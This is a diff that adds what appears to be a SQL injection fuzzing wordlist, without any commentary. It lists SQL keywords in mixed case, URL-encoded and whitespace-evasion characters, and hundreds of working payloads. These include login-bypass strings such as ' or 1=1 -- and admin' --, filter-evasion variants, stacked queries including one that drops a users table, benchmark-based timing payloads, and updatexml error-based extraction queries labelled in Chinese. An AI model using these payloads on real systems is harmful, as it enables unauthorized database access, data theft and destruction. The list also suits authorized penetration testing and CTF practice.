@@ -1,0 +1,583 @@
+length
+Length
++
+handler
+like
+LiKe
+select
+SeleCT
+sleep
+SLEEp
+database
+DATABASe
+delete
+having
+or
+oR
+as
+As
+-~
+BENCHMARK
+limit
+LimIt
+left
+Left
+SELECT
+insert
+insERT
+INSERT
+right
+--+
+INFORMATION
+--
+;
+!
+%
+xor
+<>
+(
+>
+<
+)
+.
+^
+=
+AND
+ANd
+BY
+By
+CAST
+COLUMN
+COlumn
+COUNT
+Count
+CREATE
+END
+case
+'1'='1
+when
+admin'
+"
+REVERSE
+ascii
+ASSIC
+ASSic
+union
+UNIon
+UNION
+&
+&&
+||
+oorr
+/
+//
+//*
+*/*
+/**/
+anandd
+GROUP
+HAVING
+IF
+INTO
+JOIN
+LEAVE
+LEFT
+LEVEL
+LIKE
+NAMES
+NEXT
+NULL
+OF
+ON
+|
+information_schema
+user
+OR
+ORDER
+ORD
+SCHEMA
+SET
+TABLE
+THEN
+UPDATE
+USER
+USING
+VALUE
+VALUES
+WHEN
+WHERE
+ADD
+prepare
+set
+update
+drop
+inset
+CONCAT
+GROUP_CONCAT
+group_concat
+DATABASE
+DATABASES
+alter
+DELETE
+DROP
+floor
+rand()
+information_schema.tables
+TABLE_SCHEMA
+%df
+concat_ws()
+concat
+LIMIT
+extractvalue
+order
+CAST()
+by
+OUTFILE
+RENAME
+REPLACE
+updatexml
+SHOW
+SQL
+TRUE
+instr
+benchmark
+format
+bin
+substring
+ord
+VARCHAR
+VERSION
+/*
+`
+,
+users
+%0a
+%0A
+%0b
+mid
+for
+BEFORE
+REGEXP
+RLIKE
+in
+sys schemma
+SEPARATOR
+XOR
+CURSOR
+FLOOR
+sys.schema_table_statistics_with_buffer
+INFILE
+count
+%0c
+from
+%0d
+%a0
+@
+else
+%27
+%23
+%22
+%20
+'or 1=1/*
+"or "a"="a
+"or 1=1--
+"or"="
+"or"="a'='a
+"or1=1--
+"or=or"
+''or'='or'
+') or ('a'='a
+'.).or.('.a.'='.a
+'or 1=1
+'or 1=1--
+'or"="a'='a
+'or' '1'='1'
+'or''='
+'or''=''or''='
+'or'='1'
+'or'='or'
+'or.'a.'='a
+'or1=1--
+1'or'1'='1
+a'or' 1=1--
+a'or'1=1--
+or 'a'='a'
+or 1=1--
+or1=1--
+or 1=1
+or 1=1–
+or 1=1#
+or 1=1/*
+admin” or “1”=”1″–
+admin” or “1”=”1″#
+admin” or “1”=”1″/*
+admin”or 1=1 or “”=”
+admin” or 1=1
+admin” or 1=1–
+admin” or 1=1#
+admin” or 1=1/*
+admin”) or (“1″=”1
+admin”) or (“1″=”1”–
+admin”) or (“1″=”1″#
+admin”) or (“1″=”1″/*
+admin”) or “1”=”1
+admin”) or “1”=”1″–
+admin”) or “1”=”1″#
+admin”) or “1”=”1″/*
+admin’ —
+admin’ #
+admin’/*
+admin’ or ‘1’=’1
+admin’ or ‘1’=’1′–
+admin’ or ‘1’=’1’#
+admin’ or ‘1’=’1’/*
+admin’or 1=1 or ”=’
+admin’ or 1=1
+admin’ or 1=1–
+admin’ or 1=1#
+admin’ or 1=1/*
+admin’) or (‘1’=’1
+admin’) or (‘1’=’1’–
+admin’) or (‘1’=’1’#
+admin’) or (‘1’=’1’/*
+admin’) or ‘1’=’1
+admin’) or ‘1’=’1′–
+admin’) or ‘1’=’1’#
+admin’) or ‘1’=’1’/*
+·
+~
+！
+$
+*
+-
+_
+[
+]
+{
+}
+:
+'
+\
+\\
+?
+!=
+not in
+between
+NOT BETWEEN
+<=>
+rlike
+is null
+is not null
+-- --
+where
+schema
+table_name
+table_schema
+infromation_scheme.tables
+infromation_scheme.columns
+tables
+columns
+column_name
+and
+group by
+except
+intersept
+asc
+desc
+distinct
+union select
+regexp
+lpad
+unhex
+conv
+if
+substr
+into
+outfile
+load_file
+rand
+concat_ws
+char
+infromation_schema
+' OR '1'='1
+' OR 1=1 --
+' OR 1=1 #
+' OR '1'='1' --
+' OR '1'='1' #
+" OR 1=1 --
+" OR "1"="1
+admin' --
+admin' #
+admin'/*
+' OR 1=1 -- -
+' OR 1=1 /*
+') OR ('1'='1
+' OR '1'='1'/*
+1' OR '1'='1'=%271
+' OR 1=1 LIMIT 1 --
+' OR '1'='1' ORDER BY 1 --
+'or'1'='1'--%0c
+'or'2'='2'--%0c
+' or 1=1--%0c
+'||'a'='a'--%0c
+' OR 'x'='x'--%0c
+'/**/or/**/'1'='1'/**/--
+'/**/or/**/1=1/**/--
+'/**/||/**/'1'='1'/**/--
+'/**/and/**/'1'='1'/**/--
+admin'/**/or/**/'1'='1'/**/--
+'%2Bor%2B'1'='1'--
+'/*!or*/'1'='1'--
+'||'1'='1'/*/
+'--%0b'
+admin' oorr 1=1 #
+' oorr 1=1#
+admin'or 1=1#
+aaaa*/'
+')or('a'='a
+'or 1=1–
+a'or' 1=1–
+"or 1=1–
+'or'a'='a
+'or"='
+1 or '1'='1'=1
+1 or '1'='1′ or 1=1
+'OR 1=1%00
+"or 1=1%00
+'xor
+admin' or 'a'='a
+something
+'OR '1'='1
+1'or'1'='
+admin' OR 1=1/*
+' or 1=1#
+'=0#
+'>-1#
+'<1#
+1'<99#
+'=0=1#
+'<=>0#
+'=0=1=1=1=1=1#
+'=1<>1#
+'<>1#
+1'<>99999#
+'!=2!=3!=4#
+'|0#
+'&0#
+'^0#
+'<<0#
+'>>0#
+'&''#
+'%11&1#
+'&1&1#
+'|0&1#
+'<<0|0#
+'<<0>>0#
+'*9#
+'/9#
+'%9#
+'+0#
+'-0#
+'+2+5-7#
+'+0+0-0#
+'-0-0-0-0-0#
+'*9*8*7*6*5#
+'/2/3/4#
+'%12%34%56%78#
+'/**/+/**/0#
+'-----0#
+'+++0+++++0*0#
+'<hex(1)#
+'=left(0x30,1)#
+'=right(0,1)#
+'!=curdate()#
+'-reverse(0)#
+'=ltrim(0)#
+'<abs(1)#
+'*round(1,1)#
+'&left(0,0)#
+'*round(0,1)*round(0,1)#
+'=upper     (0)#
+' <1 and 1#
+'xor 1#
+'div 1#
+'is not null#
+admin' order by'
+admin' group by'
+'like 0#
+'between 1 and 1#
+'regexp 1#
+'='
+'<>'1
+'>1='
+0'='0
+'<1 and 1>'
+'<>ifnull(1,2)='1
+'=round(0,1)='1
+'*0*'
+'+'
+'-'
+'+1-1-'
+'+(0-0)#
+'=0<>((reverse(1))-(reverse(1)))#
+'<(8*7)*(6*5)*(4*3)#
+'&(1+1)-2#
+'>(0-100)#
+' or '
+' || '
+' or '1'='1' --
+" or "1"="1" --
+' or 1=1 --
+" or 1=1 --
+" or 1=1#
+' or 1=1/*
+" or 1=1/*
+' or '1'='1'#
+" or "1"="1"#
+' or 'x'='x
+" or "x"="x
+' or 'a'='a
+" or "a"="a
+' or 1=1 limit 1 --
+' or 1=1 limit 1#
+' or 1=1 offset 0 --
+' or '1' like '1
+" or "1" like "1
+' or 1 in (1) --
+' or 1 between 1 and 1 --
+') or ('1'='1
+') or 1=1 --
+') or 1=1#
+') or '1'='1' --
+') or "1"="1" --
+')) or (('1'='1
+')) or 1=1 --
+')) or '1'='1' --
+' or 1=1 and ('1'='1
+" or 1=1 and ("1"="1
+' and ('1'='1') or '1'='1
+' and 1=1) or '1'='1
+' or (1=1) and '1'='1
+'/**/or/**/1=1#
+'/*!or*/ 1=1 --
+'/*!50000or*/ 1=1 --
+'%0bor%0b1=1%0b--
+'%0aor%0a1=1%0a--
+'%0dor%0d1=1%0d--
+'%09or%091=1%09--
+'%20or%201=1%20--
+'%a0or%a01=1%a0--
+'%00or%001=1%00--
+'--%0aor%0a1=1%0a--
+'#%0aor%0a1=1%0a--
+'/**/or/**/1=1/**/#
+'%2d%2d%20or%201=1%20--
+' or 1=1 xor 0 --
+' or 1=1 and 1=1 --
+' or 1=2 or 1=1 --
+' and 1=1 or '1'='1
+' && 1=1 --
+' || 1=1 --
+' xor 1=1 --
+' & 1=1 --
+' | 1=1 --
+' ^ 1=1 --
+' and 1=1 && '1'='1
+' or 1=1 || '1'='1
+' or not 1=2 --
+' or not 1=1 and 1=1 --
+' or length('a')=1 --
+' or ascii('a')=97 --
+' or ord('a')=97 --
+' or bin(1)=1 --
+' or hex(1)=1 --
+' or oct(1)=1 --
+' or abs(-1)=1 --
+' or round(1.5)=2 --
+' or floor(1.9)=1 --
+' or ceil(1.1)=2 --
+' or if(1=1,1,0)=1 --
+' or case when 1=1 then 1 else 0 end=1 --
+' or nullif(1,2)=1 --
+' or coalesce(null,1)=1 --
+' or greatest(1,0)=1 --
+' or least(1,2)=1 --
+' or 2-1=1 --
+' or 2*0.5=1 --
+' or 4/4=1 --
+' or 10%9=1 --
+' or 1<<0=1 --
+' or 1>>0=1 --
+' or 1^0=1 --
+' or ~0=-1 --
+' or 1&1=1 --
+' or 1|0=1 --
+' or 2=2 and 1=1 --
+' or (2-1)=(3-2) --
+' or 1+0+0+0=1 --
+' or 1*1*1=1 --
+'%20or%201%3d1%23
+'%20or%20%271%27%3d%271%27%23
+%27%20or%201%3d1%23
+%27%20or%20%271%27%3d%271%27%23
+%22%20or%201%3d1%23
+%22%20or%20%221%22%3d%221%22%23
+'%20%6f%72%20%31%3d%31%23
+'%20%4f%52%20%31%3d%31%23
+0x27206f7220313d3123
+0x27206f72202731273d27312723
+%2527%2520or%25201%253d1%2523
+%2527%2520or%2520%25271%2527%253d%25271%2527%2523
+%2522%2520or%25201%253d1%2523
+%2522%2520or%2520%25221%2522%253d%25221%2522%2523
+%25%32%37%20%6f%72%20%31%3d%31%23
+' or 1=1;#
+' or 1=1`#
+' or 1=1|#
+' or 1=1&#
+' or 1=1~#
+' or 1=1!#
+' or 1=1@#
+' or 1=1$#
+' or 1=1%#
+' or 1=1^#
+' or 1=1*#
+' or 1=1/#
+' or 1=1+#
+' or 1=1-#
+'or'1'='1
+'or'1'='1'
+'or'x'='x
+'or1=1
+'or1=1#
+"or"1"="1
+"or"x"="x
+"or"a"="a
+"or1=1
+"or1=1#
+' or 1=1; select 1 --
+' or 1=1; drop table users --
+' or 1=1; select * from users --
+' or 1=1; select database() --
+' or 1=1; select user() --
+' or 1=1; select version() --
+' or 1=1; select @@version --
+' or 1=1; select 1,2,3 --
+' or connection_id()>0 --
+' or last_insert_id()>0 --
+' or row_count()>=0 --
+' or found_rows()>=0 --
+' or benchmark(10000000,md5('a')) --
+报错注入查库名
+1'or(updatexml(1,concat(0x7e,(select(database())),0x7e),1))or'#
+报错注入查表名
+1'or(updatexml(1,concat(0x7e,(select(group_concat(table_name))from(information_schema.tables)where(table_schema)like(database())),0x7e),1))or'#
+报错注入查字段
+1'or(updatexml(1,concat(0x7e,(select(group_concat(column_name))from(information_schema.columns)where(table_name)like('H4rDsq1')),0x7e),1))or'#
+not
+CHAR
+greatest
+strcmp
+offset
+hex
+()
